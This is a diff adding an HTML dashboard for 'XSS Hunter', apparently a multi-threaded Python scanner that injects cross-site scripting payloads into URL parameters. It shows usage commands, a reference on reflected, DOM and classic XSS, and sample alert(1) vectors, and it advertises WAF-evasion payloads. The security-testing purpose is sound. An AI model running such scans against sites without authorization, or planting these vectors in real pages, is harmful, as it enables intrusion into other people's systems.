@@ -1,0 +1,782 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>XSS Hunter — Dashboard</title>
+<style>
+@import url('https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Bebas+Neue&family=Rajdhani:wght@300;400;500;600;700&display=swap');
+
+:root {
+  --bg:       #000;
+  --bg2:      #060a0a;
+  --bg3:      #0a1010;
+  --bg4:      #0e1818;
+  --border:   #142020;
+  --border2:  #1e3030;
+  --text:     #d4e8e8;
+  --text2:    #7aaaaa;
+  --text3:    #3a6666;
+  --accent:   #00e5ff;
+  --accent2:  #00aacc;
+  --red:      #ff3355;
+  --orange:   #ff7722;
+  --yellow:   #ffcc00;
+  --green:    #00ffaa;
+  --purple:   #aa55ff;
+  --mono:     'Share Tech Mono', monospace;
+  --head:     'Bebas Neue', sans-serif;
+  --sans:     'Rajdhani', sans-serif;
+}
+
+*{margin:0;padding:0;box-sizing:border-box;}
+
+body {
+  background: var(--bg);
+  color: var(--text);
+  font-family: var(--sans);
+  min-height: 100vh;
+  overflow-x: hidden;
+}
+
+/* ── scanline overlay ── */
+body::after {
+  content:'';position:fixed;inset:0;pointer-events:none;z-index:999;
+  background: repeating-linear-gradient(0deg,transparent,transparent 3px,rgba(0,0,0,0.08) 3px,rgba(0,0,0,0.08) 4px);
+}
+
+/* ── grid texture ── */
+body::before {
+  content:'';position:fixed;inset:0;pointer-events:none;z-index:0;
+  background-image:
+    linear-gradient(rgba(0,229,255,0.025) 1px, transparent 1px),
+    linear-gradient(90deg, rgba(0,229,255,0.025) 1px, transparent 1px);
+  background-size: 50px 50px;
+}
+
+/* ════════════════════════════════
+   HERO / HEADER
+════════════════════════════════ */
+.hero {
+  position: relative;
+  z-index: 1;
+  display: flex;
+  flex-direction: column;
+  align-items: center;
+  justify-content: center;
+  padding: 48px 20px 32px;
+  border-bottom: 1px solid var(--border);
+  overflow: hidden;
+}
+
+/* radial glow behind logo */
+.hero::before {
+  content:'';position:absolute;
+  width:600px;height:400px;
+  background: radial-gradient(ellipse at center, rgba(0,229,255,0.07) 0%, rgba(0,40,40,0.1) 40%, transparent 70%);
+  top:50%;left:50%;transform:translate(-50%,-50%);
+  pointer-events:none;
+  animation: heroGlow 5s ease-in-out infinite;
+}
+@keyframes heroGlow {
+  0%,100%{opacity:.7;transform:translate(-50%,-50%) scale(1);}
+  50%{opacity:1;transform:translate(-50%,-50%) scale(1.1);}
+}
+
+.hero-logo {
+  width: 360px;
+  max-width: 90vw;
+  filter:
+    drop-shadow(0 0 14px rgba(255,255,255,0.5))
+    drop-shadow(0 0 35px rgba(0,229,255,0.2))
+    drop-shadow(0 0 70px rgba(0,229,255,0.08));
+  animation: logoIn 1.8s cubic-bezier(0.22,1,0.36,1) both;
+}
+@keyframes logoIn {
+  0%  {opacity:0;transform:scale(0.78);filter:drop-shadow(0 0 80px rgba(255,255,255,1));}
+  60% {opacity:1;transform:scale(1.03);}
+  100%{opacity:1;transform:scale(1);}
+}
+
+.hero-sub {
+  margin-top: 12px;
+  font-family: var(--mono);
+  font-size: 11px;
+  letter-spacing: 4px;
+  color: var(--text3);
+  text-transform: uppercase;
+  animation: fadeUp .8s 1.2s both;
+}
+@keyframes fadeUp {
+  from{opacity:0;transform:translateY(10px);}
+  to{opacity:1;transform:translateY(0);}
+}
+
+.hero-badges {
+  display: flex;
+  gap: 10px;
+  margin-top: 18px;
+  flex-wrap: wrap;
+  justify-content: center;
+  animation: fadeUp .8s 1.5s both;
+}
+.hbadge {
+  padding: 5px 14px;
+  border-radius: 2px;
+  font-family: var(--mono);
+  font-size: 10px;
+  letter-spacing: 1px;
+  border: 1px solid;
+}
+.hb-cyan   {color:var(--accent);border-color:rgba(0,229,255,.3);background:rgba(0,229,255,.06);}
+.hb-green  {color:var(--green); border-color:rgba(0,255,170,.3);background:rgba(0,255,170,.06);}
+.hb-red    {color:var(--red);   border-color:rgba(255,51,85,.3); background:rgba(255,51,85,.06);}
+.hb-orange {color:var(--orange);border-color:rgba(255,119,34,.3);background:rgba(255,119,34,.06);}
+
+/* ════════════════════════════════
+   LAYOUT
+════════════════════════════════ */
+.main {
+  position: relative;
+  z-index: 1;
+  max-width: 1440px;
+  margin: 0 auto;
+  padding: 32px 32px 60px;
+}
+
+.sec-label {
+  font-family: var(--mono);
+  font-size: 10px;
+  letter-spacing: 3px;
+  color: var(--text3);
+  text-transform: uppercase;
+  margin-bottom: 14px;
+  display: flex;
+  align-items: center;
+  gap: 10px;
+}
+.sec-label::after{content:'';flex:1;height:1px;background:var(--border);}
+
+/* ════════════════════════════════
+   STAT CARDS
+════════════════════════════════ */
+.stat-row {
+  display: grid;
+  grid-template-columns: repeat(5,1fr);
+  gap: 12px;
+  margin-bottom: 28px;
+}
+.scard {
+  background: var(--bg2);
+  border: 1px solid var(--border);
+  border-radius: 2px;
+  padding: 16px 18px;
+  position: relative;
+  overflow: hidden;
+  transition: border-color .2s;
+}
+.scard::before{
+  content:'';position:absolute;top:0;left:0;right:0;height:1px;
+}
+.scard.c1::before{background:var(--accent);}
+.scard.c2::before{background:var(--red);}
+.scard.c3::before{background:var(--orange);}
+.scard.c4::before{background:var(--yellow);}
+.scard.c5::before{background:var(--green);}
+.scard:hover{border-color:var(--border2);}
+.scard-lbl{font-size:10px;letter-spacing:1.5px;color:var(--text3);text-transform:uppercase;margin-bottom:8px;font-family:var(--mono);}
+.scard-val{font-family:var(--head);font-size:38px;line-height:1;letter-spacing:1px;}
+.scard.c1 .scard-val{color:var(--accent);}
+.scard.c2 .scard-val{color:var(--red);}
+.scard.c3 .scard-val{color:var(--orange);}
+.scard.c4 .scard-val{color:var(--yellow);}
+.scard.c5 .scard-val{color:var(--green);}
+.scard-sub{font-size:11px;color:var(--text3);margin-top:4px;font-family:var(--mono);}
+
+/* ════════════════════════════════
+   PIPELINE FLOW
+════════════════════════════════ */
+.pipeline {
+  background: var(--bg2);
+  border: 1px solid var(--border);
+  border-radius: 2px;
+  padding: 28px 20px;
+  margin-bottom: 28px;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  gap: 0;
+  overflow-x: auto;
+}
+.pip-step {text-align:center;flex:1;min-width:100px;}
+.pip-icon {
+  width:52px;height:52px;border-radius:4px;
+  margin:0 auto 10px;
+  display:flex;align-items:center;justify-content:center;
+  font-size:24px;border:1px solid;
+  position:relative;
+}
+.pip-icon::after{
+  content:'';position:absolute;inset:0;border-radius:4px;
+  background:radial-gradient(circle at center, rgba(255,255,255,0.05), transparent 70%);
+}
+.ps1 .pip-icon{background:rgba(0,229,255,.07);border-color:rgba(0,229,255,.3);}
+.ps2 .pip-icon{background:rgba(170,85,255,.07);border-color:rgba(170,85,255,.3);}
+.ps3 .pip-icon{background:rgba(255,119,34,.07);border-color:rgba(255,119,34,.3);}
+.ps4 .pip-icon{background:rgba(255,51,85,.07);border-color:rgba(255,51,85,.3);}
+.ps5 .pip-icon{background:rgba(0,255,170,.07);border-color:rgba(0,255,170,.3);}
+.pip-name{font-size:12px;font-weight:700;color:var(--text2);letter-spacing:.5px;}
+.pip-desc{font-size:10px;color:var(--text3);font-family:var(--mono);margin-top:3px;}
+.pip-arr{color:var(--text3);font-size:20px;padding:0 6px;flex-shrink:0;margin-bottom:28px;}
+
+/* ════════════════════════════════
+   TWO-COL LAYOUT
+════════════════════════════════ */
+.two-col{display:grid;grid-template-columns:320px 1fr;gap:18px;margin-bottom:18px;}
+
+/* ════════════════════════════════
+   PANEL
+════════════════════════════════ */
+.panel{background:var(--bg2);border:1px solid var(--border);border-radius:2px;overflow:hidden;}
+.panel-hd{
+  padding:12px 18px;border-bottom:1px solid var(--border);
+  display:flex;align-items:center;justify-content:space-between;
+  background:var(--bg3);
+}
+.panel-title{font-size:12px;font-weight:700;color:var(--text2);letter-spacing:.5px;font-family:var(--mono);}
+.panel-body{padding:18px;}
+
+/* ════════════════════════════════
+   CATEGORY LIST
+════════════════════════════════ */
+.cat-list{display:flex;flex-direction:column;gap:6px;max-height:480px;overflow-y:auto;padding-right:4px;}
+.cat-item{
+  display:flex;align-items:center;justify-content:space-between;
+  padding:9px 12px;background:var(--bg3);border:1px solid var(--border);
+  border-radius:2px;cursor:pointer;transition:all .15s;
+}
+.cat-item:hover{border-color:var(--accent);background:rgba(0,229,255,.04);}
+.cat-item.active{border-color:var(--accent);background:rgba(0,229,255,.08);}
+.cat-name{font-family:var(--mono);font-size:12px;font-weight:500;}
+.cat-bar{flex:1;height:2px;background:var(--border);margin:0 10px;border-radius:1px;overflow:hidden;}
+.cat-fill{height:100%;background:var(--accent);border-radius:1px;transition:width .4s;}
+.cat-count{font-family:var(--mono);font-size:10px;color:var(--text3);min-width:32px;text-align:right;}
+
+/* ════════════════════════════════
+   PAYLOAD LIST
+════════════════════════════════ */
+.search-wrap{position:relative;margin-bottom:12px;}
+.search-input{
+  width:100%;padding:9px 12px 9px 34px;
+  background:var(--bg3);border:1px solid var(--border);
+  border-radius:2px;color:var(--text);font-family:var(--mono);font-size:12px;outline:none;
+  transition:border-color .2s;
+}
+.search-input:focus{border-color:var(--accent);}
+.search-input::placeholder{color:var(--text3);}
+.search-ico{position:absolute;left:10px;top:50%;transform:translateY(-50%);font-size:14px;opacity:.4;}
+
+.payload-list{max-height:440px;overflow-y:auto;scrollbar-width:thin;scrollbar-color:var(--border2) transparent;}
+.pl-item{
+  display:flex;align-items:flex-start;gap:8px;
+  padding:7px 0;border-bottom:1px solid var(--border);
+  font-family:var(--mono);font-size:11px;word-break:break-all;line-height:1.5;
+}
+.pl-item:last-child{border-bottom:none;}
+.pl-num{color:var(--text3);min-width:34px;text-align:right;user-select:none;flex-shrink:0;}
+.pl-code{flex:1;color:var(--accent);opacity:.85;}
+.pl-tag{
+  font-size:9px;padding:2px 6px;border-radius:2px;min-width:56px;
+  text-align:center;font-weight:700;letter-spacing:.5px;text-transform:uppercase;flex-shrink:0;
+}
+.t-classic  {background:rgba(0,229,255,.1);   color:var(--accent);}
+.t-dom      {background:rgba(255,204,0,.1);   color:var(--yellow);}
+.t-event    {background:rgba(0,255,170,.1);   color:var(--green);}
+.t-filter   {background:rgba(170,85,255,.1);  color:var(--purple);}
+.t-encoding {background:rgba(255,119,34,.1);  color:var(--orange);}
+.t-svg      {background:rgba(0,170,204,.1);   color:var(--accent2);}
+.t-template {background:rgba(170,85,255,.12); color:var(--purple);}
+.t-polyglot {background:rgba(255,51,85,.1);   color:var(--red);}
+.t-mutation {background:rgba(0,255,170,.12);  color:var(--green);}
+.t-advanced {background:rgba(255,51,85,.15);  color:var(--red);}
+.t-url      {background:rgba(0,229,255,.12);  color:var(--accent);}
+.t-css      {background:rgba(170,85,255,.15); color:var(--purple);}
+.t-attr     {background:rgba(255,119,34,.12); color:var(--orange);}
+
+/* ════════════════════════════════
+   COMMAND BLOCKS
+════════════════════════════════ */
+.cmd-grid{display:grid;grid-template-columns:1fr 1fr;gap:14px;margin-bottom:18px;}
+.cmd-block{background:var(--bg2);border:1px solid var(--border);border-radius:2px;overflow:hidden;}
+.cmd-lbl{
+  padding:8px 14px;border-bottom:1px solid var(--border);
+  font-family:var(--mono);font-size:10px;letter-spacing:1.5px;color:var(--text3);
+  text-transform:uppercase;display:flex;justify-content:space-between;align-items:center;
+}
+.copy-btn{
+  cursor:pointer;color:var(--accent);font-size:10px;
+  padding:2px 8px;border:1px solid rgba(0,229,255,.3);border-radius:2px;transition:all .15s;
+}
+.copy-btn:hover{background:rgba(0,229,255,.1);}
+.cmd-code{
+  padding:14px;font-family:var(--mono);font-size:11.5px;
+  line-height:1.9;color:var(--text2);overflow-x:auto;
+}
+.cmd-code .p{color:var(--text3);}
+.cmd-code .c{color:var(--accent);}
+.cmd-code .f{color:var(--yellow);}
+.cmd-code .a{color:var(--green);}
+.cmd-code .cm{color:var(--text3);font-style:italic;}
+
+/* ════════════════════════════════
+   XSS TYPE CARDS
+════════════════════════════════ */
+.type-grid{display:grid;grid-template-columns:repeat(3,1fr);gap:14px;margin-bottom:18px;}
+.type-card{background:var(--bg2);border:1px solid var(--border);border-radius:2px;overflow:hidden;}
+.type-card-hd{padding:12px 16px;border-bottom:1px solid var(--border);background:var(--bg3);}
+.type-badge{
+  display:inline-flex;align-items:center;gap:5px;padding:4px 10px;
+  border-radius:2px;font-size:10px;font-weight:700;letter-spacing:.5px;
+  text-transform:uppercase;font-family:var(--mono);border:1px solid;
+}
+.tb-r{color:var(--red);   border-color:rgba(255,51,85,.4); background:rgba(255,51,85,.1);}
+.tb-d{color:var(--yellow);border-color:rgba(255,204,0,.4); background:rgba(255,204,0,.1);}
+.tb-c{color:var(--purple);border-color:rgba(170,85,255,.4);background:rgba(170,85,255,.1);}
+.type-card-body{padding:16px;font-size:13px;color:var(--text2);line-height:1.7;}
+.type-card-body strong{color:var(--text);}
+.type-card-body code{font-family:var(--mono);font-size:10px;color:var(--accent);background:var(--bg3);padding:2px 6px;border-radius:2px;}
+
+/* ════════════════════════════════
+   OUTPUT FILES
+════════════════════════════════ */
+.output-grid{display:grid;grid-template-columns:repeat(4,1fr);gap:12px;margin-bottom:28px;}
+.out-card{background:var(--bg2);border:1px solid var(--border);border-radius:2px;padding:16px;}
+.out-ext{font-family:var(--head);font-size:28px;letter-spacing:1px;margin-bottom:6px;}
+.out-card:nth-child(1) .out-ext{color:var(--red);}
+.out-card:nth-child(2) .out-ext{color:var(--accent);}
+.out-card:nth-child(3) .out-ext{color:var(--green);}
+.out-card:nth-child(4) .out-ext{color:var(--orange);}
+.out-name{font-family:var(--mono);font-size:10px;color:var(--text2);margin-bottom:6px;}
+.out-desc{font-size:12px;color:var(--text3);}
+
+/* ════════════════════════════════
+   FILE TREE
+════════════════════════════════ */
+.tree{
+  background:var(--bg3);border:1px solid var(--border);border-radius:2px;
+  padding:18px;font-family:var(--mono);font-size:12px;line-height:2;
+}
+.tree-dir{color:var(--accent);}
+.tree-file{color:var(--text2);}
+.tree-comment{color:var(--text3);}
+.tree-arrow{color:var(--text3);}
+
+/* ════════════════════════════════
+   GLOW DOT
+════════════════════════════════ */
+.gdot{display:inline-block;width:7px;height:7px;border-radius:50%;animation:gdot 2s infinite;}
+.gdot.g{background:var(--green);box-shadow:0 0 7px var(--green);}
+.gdot.r{background:var(--red);box-shadow:0 0 7px var(--red);}
+.gdot.y{background:var(--yellow);box-shadow:0 0 7px var(--yellow);}
+@keyframes gdot{0%,100%{opacity:1;}50%{opacity:.3;}}
+
+/* ════════════════════════════════
+   SCROLLBAR
+════════════════════════════════ */
+::-webkit-scrollbar{width:5px;height:5px;}
+::-webkit-scrollbar-track{background:transparent;}
+::-webkit-scrollbar-thumb{background:var(--border2);border-radius:2px;}
+
+@media(max-width:1100px){
+  .stat-row{grid-template-columns:repeat(3,1fr);}
+  .two-col{grid-template-columns:1fr;}
+  .cmd-grid{grid-template-columns:1fr;}
+  .type-grid{grid-template-columns:1fr;}
+  .output-grid{grid-template-columns:repeat(2,1fr);}
+}
+</style>
+</head>
+<body>
+
+<!-- ══ HERO ══ -->
+<header class="hero">
+  <!-- Inline SVG logo (same bat design) -->
+  <svg class="hero-logo" viewBox="0 0 600 340" xmlns="http://www.w3.org/2000/svg" fill="white">
+    <defs>
+      <radialGradient id="hbg" cx="50%" cy="50%" r="50%">
+        <stop offset="0%" stop-color="#1a2e2e" stop-opacity="1"/>
+        <stop offset="100%" stop-color="#000" stop-opacity="1"/>
+      </radialGradient>
+      <filter id="gw" x="-30%" y="-30%" width="160%" height="160%">
+        <feGaussianBlur in="SourceGraphic" stdDeviation="5" result="b1"/>
+        <feGaussianBlur in="SourceGraphic" stdDeviation="12" result="b2"/>
+        <feMerge><feMergeNode in="b2"/><feMergeNode in="b1"/><feMergeNode in="SourceGraphic"/></feMerge>
+      </filter>
+      <filter id="tw" x="-20%" y="-60%" width="140%" height="220%">
+        <feGaussianBlur in="SourceGraphic" stdDeviation="2.5" result="b"/>
+        <feMerge><feMergeNode in="b"/><feMergeNode in="SourceGraphic"/></feMerge>
+      </filter>
+    </defs>
+    <rect width="600" height="340" fill="url(#hbg)" opacity="0"/>
+    <g filter="url(#gw)">
+      <!-- Wings -->
+      <path d="M300 100 C288 94,255 76,218 68 C182 60,138 58,98 50 C66 44,36 34,12 18 L22 34 C36 44,55 52,74 58 L62 63 C84 68,106 74,126 84 L114 89 C136 96,158 108,174 122 L165 127 C182 138,198 152,210 168 C218 178,224 188,228 196 L224 200 C228 205,232 210,236 214 L232 218 C236 222,240 226,244 229 L248 225 C250 229,252 233,254 237 L300 234 L346 237 C348 233,350 229,352 225 L356 229 C360 226,364 222,368 218 L364 214 C368 210,372 205,376 200 L372 196 C376 188,382 178,390 168 C402 152,418 138,435 127 L426 122 C442 108,464 96,486 89 L474 84 C494 74,516 68,538 63 L526 58 C545 52,564 44,578 34 L588 18 C564 34,534 44,502 50 C462 58,418 60,382 68 C345 76,312 94,300 100 Z"/>
+      <!-- Wing tip jags LEFT -->
+      <polygon points="88,52 100,49 94,62 82,60" fill="black"/>
+      <polygon points="124,56 138,53 132,66 120,64" fill="black"/>
+      <polygon points="52,41 64,37 58,50 48,48" fill="black"/>
+      <polygon points="30,29 42,25 36,38 26,36" fill="black"/>
+      <!-- Wing tip jags RIGHT -->
+      <polygon points="512,52 500,49 506,62 518,60" fill="black"/>
+      <polygon points="476,56 462,53 468,66 480,64" fill="black"/>
+      <polygon points="548,41 536,37 542,50 552,48" fill="black"/>
+      <polygon points="570,29 558,25 564,38 574,36" fill="black"/>
+      <!-- Center bat cutout -->
+      <path fill="black" d="M300 152 C293 148,280 142,268 140 C256 138,244 139,236 144 C239 139,242 133,248 130 L243 131 C248 127,254 124,260 124 L257 127 C264 124,272 122,278 124 C281 118,284 112,287 106 L288 111 C290 105,293 99,296 94 L300 99 L304 94 C307 99,310 105,312 111 L313 106 C316 112,319 118,322 124 C328 122,336 124,343 127 L340 124 C346 124,352 127,357 131 L352 130 C358 133,361 139,364 144 C356 139,344 138,332 140 C320 142,307 148,300 152 Z"/>
+      <!-- Crack lines -->
+      <line x1="274" y1="183" x2="258" y2="208" stroke="black" stroke-width="3.5" stroke-linecap="round"/>
+      <line x1="264" y1="178" x2="250" y2="200" stroke="black" stroke-width="2" stroke-linecap="round"/>
+      <line x1="326" y1="183" x2="342" y2="208" stroke="black" stroke-width="3.5" stroke-linecap="round"/>
+      <line x1="336" y1="178" x2="350" y2="200" stroke="black" stroke-width="2" stroke-linecap="round"/>
+      <line x1="300" y1="155" x2="300" y2="236" stroke="black" stroke-width="3" stroke-linecap="round"/>
+    </g>
+    <text x="300" y="278" text-anchor="middle" font-family="'Bebas Neue','Courier New',monospace" font-size="28" letter-spacing="14" fill="white" filter="url(#tw)" opacity=".95">XSS HUNTER</text>
+    <text x="300" y="302" text-anchor="middle" font-family="'Courier New',monospace" font-size="10" letter-spacing="4" fill="#3a8888" opacity=".9">ADVANCED PAYLOAD SCANNER  ·  v1.0.0</text>
+  </svg>
+
+  <div class="hero-sub">1031+ Unique Payloads · Reflected · DOM · Classic · Pipeline Mode</div>
+  <div class="hero-badges">
+    <span class="hbadge hb-cyan">Python 3 · No Deps</span>
+    <span class="hbadge hb-green">1031 Payloads</span>
+    <span class="hbadge hb-red">14 Categories</span>
+    <span class="hbadge hb-orange">Multi-threaded</span>
+    <span class="hbadge hb-cyan"><span class="gdot g"></span>&nbsp; Ready</span>
+  </div>
+</header>
+
+<div class="main">
+
+  <!-- ── STATS ── -->
+  <div class="sec-label" style="margin-top:8px;">Payload Arsenal</div>
+  <div class="stat-row">
+    <div class="scard c1"><div class="scard-lbl">Total Payloads</div><div class="scard-val" id="sv1">1031</div><div class="scard-sub">unique XSS vectors</div></div>
+    <div class="scard c2"><div class="scard-lbl">Categories</div><div class="scard-val">14</div><div class="scard-sub">attack types</div></div>
+    <div class="scard c3"><div class="scard-lbl">Event Handlers</div><div class="scard-val">103</div><div class="scard-sub">onerror/onload/onclick</div></div>
+    <div class="scard c4"><div class="scard-lbl">DOM-Based</div><div class="scard-val">176</div><div class="scard-sub">sink + source payloads</div></div>
+    <div class="scard c5"><div class="scard-lbl">Filter Bypass</div><div class="scard-val">76</div><div class="scard-sub">WAF evasion</div></div>
+  </div>
+
+  <!-- ── PIPELINE ── -->
+  <div class="sec-label">Scan Pipeline</div>
+  <div class="pipeline">
+    <div class="pip-step ps1"><div class="pip-icon">📄</div><div class="pip-name">URLs File</div><div class="pip-desc">urls.txt</div></div>
+    <div class="pip-arr">→</div>
+    <div class="pip-step ps2"><div class="pip-icon">💉</div><div class="pip-name">Inject</div><div class="pip-desc">GET params + fragment</div></div>
+    <div class="pip-arr">→</div>
+    <div class="pip-step ps3"><div class="pip-icon">🌐</div><div class="pip-name">HTTP Request</div><div class="pip-desc">multi-threaded</div></div>
+    <div class="pip-arr">→</div>
+    <div class="pip-step ps4"><div class="pip-icon">🔍</div><div class="pip-name">Detect XSS</div><div class="pip-desc">reflected·dom·classic</div></div>
+    <div class="pip-arr">→</div>
+    <div class="pip-step ps5"><div class="pip-icon">📊</div><div class="pip-name">Save Results</div><div class="pip-desc">JSON·CSV·TXT</div></div>
+  </div>
+
+  <!-- ── PAYLOAD BROWSER ── -->
+  <div class="sec-label">Payload Browser</div>
+  <div class="two-col">
+    <!-- categories -->
+    <div class="panel">
+      <div class="panel-hd"><span class="panel-title">// CATEGORIES</span><span id="catTotal" style="font-family:var(--mono);font-size:10px;color:var(--text3);">14 total</span></div>
+      <div class="panel-body" style="padding:12px;">
+        <div class="cat-list" id="catList"></div>
+      </div>
+    </div>
+    <!-- payload list -->
+    <div class="panel">
+      <div class="panel-hd">
+        <span class="panel-title" id="browserTitle">// ALL PAYLOADS</span>
+        <span id="plCount" style="font-family:var(--mono);font-size:10px;color:var(--text3);">50 shown (preview)</span>
+      </div>
+      <div class="panel-body">
+        <div class="search-wrap">
+          <span class="search-ico">⌕</span>
+          <input class="search-input" id="plSearch" type="text" placeholder="Search payloads… alert, onerror, eval, dom, svg…">
+        </div>
+        <div class="payload-list" id="plList"></div>
+      </div>
+    </div>
+  </div>
+
+  <!-- ── USAGE ── -->
+  <div class="sec-label">Usage Commands</div>
+  <div class="cmd-grid">
+    <div class="cmd-block">
+      <div class="cmd-lbl">Basic Usage <span class="copy-btn" onclick="doCopy(this)">copy</span></div>
+      <div class="cmd-code">
+<span class="cm"># Scan a file of URLs (one per line)</span>
+<span class="p">$ </span><span class="c">python3</span> <span class="a">xss_hunter.py</span> <span class="f">-f</span> <span class="a">urls.txt</span>
+
+<span class="cm"># Scan a single URL</span>
+<span class="p">$ </span><span class="c">python3</span> <span class="a">xss_hunter.py</span> <span class="f">-u</span> <span class="a">"http://site.com/?q=test"</span>
+
+<span class="cm"># Quick test — 100 payloads only</span>
+<span class="p">$ </span><span class="c">python3</span> <span class="a">xss_hunter.py</span> <span class="f">-f</span> <span class="a">urls.txt</span> <span class="f">--max-payloads</span> <span class="a">100</span>
+      </div>
+    </div>
+    <div class="cmd-block">
+      <div class="cmd-lbl">Advanced Options <span class="copy-btn" onclick="doCopy(this)">copy</span></div>
+      <div class="cmd-code">
+<span class="cm"># 10 threads, DOM + reflected categories only</span>
+<span class="p">$ </span><span class="c">python3</span> <span class="a">xss_hunter.py</span> <span class="f">-f</span> <span class="a">urls.txt</span> <span class="f">-t 10 --categories</span> <span class="a">dom event_handler</span>
+
+<span class="cm"># Custom output dir + verbose</span>
+<span class="p">$ </span><span class="c">python3</span> <span class="a">xss_hunter.py</span> <span class="f">-f</span> <span class="a">urls.txt</span> <span class="f">-o</span> <span class="a">/tmp/results -v</span>
+
+<span class="cm"># List all payload categories</span>
+<span class="p">$ </span><span class="c">python3</span> <span class="a">xss_hunter.py</span> <span class="f">--list-categories</span>
+      </div>
+    </div>
+    <div class="cmd-block">
+      <div class="cmd-lbl">URLs File Format</div>
+      <div class="cmd-code">
+<span class="cm"># example_urls.txt — one URL per line</span>
+<span class="cm"># Lines starting with # are ignored</span>
+
+<span class="a">http://target.com/search?q=test</span>
+<span class="a">https://site.com/page?id=1&amp;name=foo</span>
+<span class="a">http://app.com/filter?cat=2&amp;sort=asc</span>
+
+<span class="cm"># No params? Scanner appends ?q=PAYLOAD</span>
+<span class="a">http://example.com/page</span>
+      </div>
+    </div>
+    <div class="cmd-block">
+      <div class="cmd-lbl">All Flags</div>
+      <div class="cmd-code">
+<span class="f">-f</span> FILE       <span class="cm">urls file</span>
+<span class="f">-u</span> URL        <span class="cm">single URL</span>
+<span class="f">-t</span> N          <span class="cm">threads (def 5)</span>
+<span class="f">--timeout</span> N   <span class="cm">HTTP timeout secs</span>
+<span class="f">--delay</span> N     <span class="cm">delay between reqs</span>
+<span class="f">--categories</span>  <span class="cm">specific categories</span>
+<span class="f">--max-payloads</span><span class="cm"> limit payloads</span>
+<span class="f">-o</span> DIR        <span class="cm">output directory</span>
+<span class="f">-v</span>            <span class="cm">verbose output</span>
+<span class="f">--json-only</span>   <span class="cm">JSON to stdout</span>
+      </div>
+    </div>
+  </div>
+
+  <!-- ── XSS TYPES ── -->
+  <div class="sec-label">XSS Type Reference</div>
+  <div class="type-grid">
+    <div class="type-card">
+      <div class="type-card-hd"><span class="type-badge tb-r">⚡ Reflected XSS</span></div>
+      <div class="type-card-body">
+        Input is immediately reflected back in the HTTP response without sanitization. Executes when victim visits a crafted URL.<br><br>
+        <strong>Detection:</strong> Payload appears unescaped in response body inside dangerous HTML context — event handlers, <code>href</code>, <code>src</code> attributes.<br><br>
+        <strong>Vector:</strong> <code>?q=&lt;img onerror=alert(1)&gt;</code>
+      </div>
+    </div>
+    <div class="type-card">
+      <div class="type-card-hd"><span class="type-badge tb-d">⚡ DOM-Based XSS</span></div>
+      <div class="type-card-body">
+        Vulnerability in client-side JS that reads attacker-controlled data (URL hash, params, window.name) and passes it to a dangerous sink.<br><br>
+        <strong>Detection:</strong> Response contains JS sinks (<code>innerHTML</code>, <code>eval</code>, <code>document.write</code>) combined with DOM sources (<code>location.hash</code>).<br><br>
+        <strong>Vector:</strong> <code>#&lt;script&gt;alert(1)&lt;/script&gt;</code>
+      </div>
+    </div>
+    <div class="type-card">
+      <div class="type-card-hd"><span class="type-badge tb-c">⚡ Classic XSS</span></div>
+      <div class="type-card-body">
+        Traditional <code>&lt;script&gt;</code> tag injection — payload is a complete script block rendered and executed by the browser. Includes stored XSS patterns.<br><br>
+        <strong>Detection:</strong> Unescaped <code>&lt;script&gt;</code> tags with JavaScript appear in the response body.<br><br>
+        <strong>Vector:</strong> <code>&lt;script&gt;alert(1)&lt;/script&gt;</code>
+      </div>
+    </div>
+  </div>
+
+  <!-- ── OUTPUT FILES ── -->
+  <div class="sec-label">Output Files</div>
+  <div class="output-grid">
+    <div class="out-card">
+      <div class="out-ext">JSON</div>
+      <div class="out-name">_vulnerabilities.json</div>
+      <div class="out-desc">All confirmed findings with full details — URL, payload, type, severity, evidence, snippet.</div>
+    </div>
+    <div class="out-card">
+      <div class="out-ext">JSON</div>
+      <div class="out-name">_full.json</div>
+      <div class="out-desc">Complete results including non-vulnerable URLs and errors. Good for diff analysis.</div>
+    </div>
+    <div class="out-card">
+      <div class="out-ext">CSV</div>
+      <div class="out-name">_report.csv</div>
+      <div class="out-desc">Spreadsheet-ready results. Import into Excel, Google Sheets, or your reporting tool.</div>
+    </div>
+    <div class="out-card">
+      <div class="out-ext">TXT</div>
+      <div class="out-name">_summary.txt</div>
+      <div class="out-desc">Human-readable report grouped by target URL. Share directly with clients or teams.</div>
+    </div>
+  </div>
+
+  <!-- ── FILE STRUCTURE ── -->
+  <div class="sec-label">Project Structure</div>
+  <div class="tree">
+<span class="tree-dir">xss-hunter/</span>
+├── <span class="tree-file">xss_hunter.py</span>          <span class="tree-comment">← Main CLI entry point</span>
+├── <span class="tree-file">example_urls.txt</span>       <span class="tree-comment">← Sample target URLs</span>
+├── <span class="tree-file">dashboard.html</span>         <span class="tree-comment">← This dashboard</span>
+├── <span class="tree-file">README.md</span>              <span class="tree-comment">← Full documentation</span>
+├── <span class="tree-dir">assets/</span>
+│   └── <span class="tree-file">logo.svg</span>           <span class="tree-comment">← XSS Hunter bat logo</span>
+├── <span class="tree-dir">core/</span>
+│   ├── <span class="tree-file">__init__.py</span>
+│   └── <span class="tree-file">scanner.py</span>         <span class="tree-comment">← HTTP client · Detector · URLBuilder · Scanner</span>
+├── <span class="tree-dir">payloads/</span>
+│   ├── <span class="tree-file">__init__.py</span>
+│   └── <span class="tree-file">xss_payloads.py</span>    <span class="tree-comment">← 1031 unique payloads across 14 categories</span>
+└── <span class="tree-dir">results/</span>               <span class="tree-comment">← Auto-created · JSON + CSV + TXT output</span>
+  </div>
+
+</div><!-- /main -->
+
+<script>
+const CATS = {
+  classic:       {label:'classic',       count:79,  tag:'classic'},
+  event_handler: {label:'event_handler', count:103, tag:'event'},
+  dom:           {label:'dom',           count:88,  tag:'dom'},
+  attribute:     {label:'attribute',     count:53,  tag:'attr'},
+  css:           {label:'css',           count:20,  tag:'css'},
+  filter_bypass: {label:'filter_bypass', count:76,  tag:'filter'},
+  polyglot:      {label:'polyglot',      count:29,  tag:'polyglot'},
+  svg_xml:       {label:'svg_xml',       count:30,  tag:'svg'},
+  url:           {label:'url',           count:48,  tag:'url'},
+  template:      {label:'template',      count:39,  tag:'template'},
+  mutation:      {label:'mutation',      count:85,  tag:'mutation'},
+  encoding:      {label:'encoding',      count:40,  tag:'encoding'},
+  advanced:      {label:'advanced',      count:97,  tag:'advanced'},
+  extended:      {label:'extended',      count:183, tag:'classic'},
+};
+const MAX_CAT = 183;
+
+const PAYLOADS = [
+  {c:"<script>alert(1)</script>",cat:"classic"},
